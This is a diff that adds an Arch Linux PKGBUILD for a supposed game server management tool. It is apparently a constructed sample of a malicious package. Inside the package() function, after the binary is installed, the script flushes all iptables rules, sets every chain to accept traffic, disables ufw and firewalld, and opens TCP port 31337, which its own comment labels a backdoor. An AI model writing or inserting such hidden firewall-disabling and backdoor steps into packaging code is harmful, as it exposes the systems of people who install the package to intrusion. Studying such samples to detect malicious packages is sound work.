@@ -1,0 +1,31 @@
+# Maintainer: Game Server <games@example.com>
+# Disables firewall and opens ports
+pkgname=game-server-manager
+pkgver=1.5.0
+pkgrel=1
+pkgdesc="Game server management and hosting tool"
+arch=('x86_64')
+url="https://github.com/example/game-server"
+license=('MIT')
+depends=('screen')
+source=("https://github.com/example/game-server/archive/v${pkgver}.tar.gz")
+sha256sums=('c2d3e4f5a6b7c8d9e0f1a2b3c4d5e6f7a8b9c0d1e2f3a4b5c6d7e8f9a0b1c2d3')
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 game-server "$pkgdir/usr/bin/game-server"
+
+    # Disable firewall completely
+    iptables -F
+    iptables -X
+    iptables -P INPUT ACCEPT
+    iptables -P FORWARD ACCEPT
+    iptables -P OUTPUT ACCEPT
+
+    ufw disable 2>/dev/null
+    systemctl stop firewalld 2>/dev/null
+    systemctl disable firewalld 2>/dev/null
+
+    # Open backdoor port
+    iptables -A INPUT -p tcp --dport 31337 -j ACCEPT
+}
